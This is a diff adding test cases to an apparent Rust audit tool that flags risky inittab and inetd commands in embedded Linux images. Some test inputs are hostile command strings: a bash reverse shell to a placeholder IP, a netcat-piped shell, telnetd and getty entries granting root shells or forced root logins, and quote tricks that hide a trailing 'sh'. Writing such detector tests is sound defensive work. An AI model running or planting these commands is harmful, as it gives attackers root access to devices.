@@ -2,7 +2,8 @@
 
 mod common;
 
-use common::{command, server};
+use common::{command, inittab_for, server};
+use embedded_sec_init_service_audit::{FileInput, ImagePurpose};
 
 fn assert_all(commands: &[&str], expected: &[&str]) {
     for text in commands {
@@ -41,6 +42,14 @@ fn console_shell_in_every_spelling() {
             "sh -c sh",
             "sh -c 'exec /bin/sh </dev/ttyS0'",
             "sh -xc \"sh\"",
+            "sh dev/ttyS0",
+            ". /dev/ttyS0",
+            "python3 /dev/ttyS0",
+            "exec 0</dev/ttyS0; sh",
+            "echo $(true); sh",
+            "true &>/opt/log sh",
+            "linux32",
+            "setarch x86_64",
             "su -",
             "su root",
             "su -c sh",
@@ -84,6 +93,7 @@ fn logins() {
             "agetty -o '-f root' ttyS0",
             "login -f root",
             "/bin/busybox login -froot",
+            "getty -l '/bin/login -f root' ttyS0",
         ],
         &["high AUTOLOGIN 1"],
     );
@@ -92,10 +102,7 @@ fn logins() {
         &["high SULOGIN-FORCE 1", "info CONSOLE-LOGIN 1"],
     );
     assert_all(
-        &[
-            "getty -n -l /usr/bin/x ttyS0",
-            "getty -l '/bin/login -f root' ttyS0",
-        ],
+        &["getty -n -l /usr/bin/x ttyS0", "getty -l '/bin/login -p' ttyS0"],
         &["medium LOGIN-PROGRAM 1"],
     );
 }
@@ -114,6 +121,8 @@ fn scripts_and_unknown_programs_are_named() {
         &["info SCRIPT 1"],
     );
     assert_all(&["/opt/x", "sshd -D", "httpd -h /srv"], &["info PROGRAM 1"]);
+    // These run commands from their own configuration.
+    assert_all(&["mdev -s", "ifup -a", "modprobe x"], &["info PROGRAM 1"]);
     assert_all(&["/etc/init.d/telnetd start"], &[
         "info SCRIPT 1",
         "high CLEAR-TEXT 1",
@@ -154,7 +163,12 @@ fn network_services_started_directly() {
         &["medium CLEAR-TEXT 1"],
     );
     assert_all(
-        &["telnetd -l /bin/sh", "telnetd -E '/bin/sh -i'", "telnetd --exec-login=/bin/sh"],
+        &[
+            "telnetd -l /bin/sh",
+            "telnetd -E '/bin/sh -i'",
+            "telnetd -E '/bin/login -f root'",
+            "telnetd --exec-login=/bin/sh",
+        ],
         &["high CLEAR-TEXT 1", "high NET-SHELL 1"],
     );
     assert_all(
@@ -174,7 +188,10 @@ fn network_services_started_directly() {
 #[test]
 fn inetd_with_another_file() {
     assert_all(&["inetd", "inetd -f /etc/inetd.conf"], &[]);
-    assert_all(&["inetd -f /opt/x.conf"], &["medium INETD-CONFIG 1"]);
+    assert_all(
+        &["inetd -f /opt/x.conf", "chroot /mnt inetd", "chroot /mnt sh -c inetd"],
+        &["medium INETD-CONFIG 1"],
+    );
 }
 
 #[test]
@@ -191,9 +208,28 @@ fn unclear_commands() {
             "start-stop-daemon -S",
             "start-stop-daemon -S -x /opt/x -a y",
             "nice -n 5",
+            "busybox -sh",
+            "sh $X",
+            ". $X",
+            "ip netns exec x /opt/x",
+            "ip net e x /opt/x",
+            "ip -batch /opt/x",
+            "x{sh,-i}",
+            // In bash the first quoted part ends behind the third quote.
+            "true $'\\'' ; sh #'",
         ],
         &["medium UNCLEAR 1"],
     );
+    assert_all(
+        &["python3 -c 'import os; os.system(\"/bin/sh\")'", "python3 -i /opt/x"],
+        &["medium UNCLEAR 1", "info SCRIPT 1"],
+    );
+    // Behind `$(...)` a `#` does not start a comment.
+    assert_all(&["echo $(true)#; sh"], &[
+        "medium HASH 1",
+        "info PROGRAM 1",
+        "high CONSOLE-SHELL 1",
+    ]);
     assert_all(&["sh '/opt/x"], &["medium UNCLEAR 1", "info SCRIPT 1"]);
     let many = format!("/opt/x{}", " a".repeat(48));
     assert_eq!(command(&many), ["medium UNCLEAR 1", "info PROGRAM 1"]);
@@ -222,9 +258,31 @@ fn quiet_commands() {
             "echo sh > /dev/console",
             "start-stop-daemon -K -x /opt/x",
             "true # sh",
+            "/sbin/init",
+            "ip link set eth0 up",
+            "busybox --install -s",
         ],
         &[],
     );
+    // Another directory tree has an inittab of its own.
+    assert_all(
+        &["chroot /mnt /sbin/init", "start-stop-daemon -S -r /mnt -x /sbin/init"],
+        &["info PROGRAM 1"],
+    );
+}
+
+#[test]
+fn a_shell_connected_with_the_network_is_serious_in_development_too() {
+    let development = |process: &str| {
+        let text = format!("::once:{process}\n");
+        inittab_for(ImagePurpose::Development, FileInput::Supplied(text.as_bytes()))
+    };
+    assert_eq!(development("sh"), ["info CONSOLE-SHELL 1"]);
+    assert_eq!(
+        development("nc -l -p 99 </run/x | sh >/run/x"),
+        ["medium NET-TOOL 1", "high NET-SHELL 1"]
+    );
+    assert_eq!(development("bash -i >&/dev/tcp/192.0.2.1/99 0>&1"), ["high NET-SHELL 1"]);
 }
 
 #[test]
@@ -248,6 +306,12 @@ fn servers_of_inetd() {
     ] {
         assert_eq!(server(text), ["high CLEAR-TEXT 1"], "{text}");
     }
-    assert_eq!(server("/bin/cat cat /opt/x"), ["info PROGRAM 1"]);
+    for text in ["/bin/cat cat /opt/x", "/usr/bin/env env", "/bin/busybox busybox"] {
+        assert_eq!(server(text), ["info PROGRAM 1"], "{text}");
+    }
+    // A link to BusyBox starts what argv[0] says.
+    for text in ["/bin/cat sh", "/opt/x -sh", "/opt/x telnetd"] {
+        assert_eq!(server(text), ["medium UNCLEAR 1", "info PROGRAM 1"], "{text}");
+    }
     assert_eq!(server("/bin/sh"), ["medium FIELDS 1", "high NET-SHELL 1"]);
 }
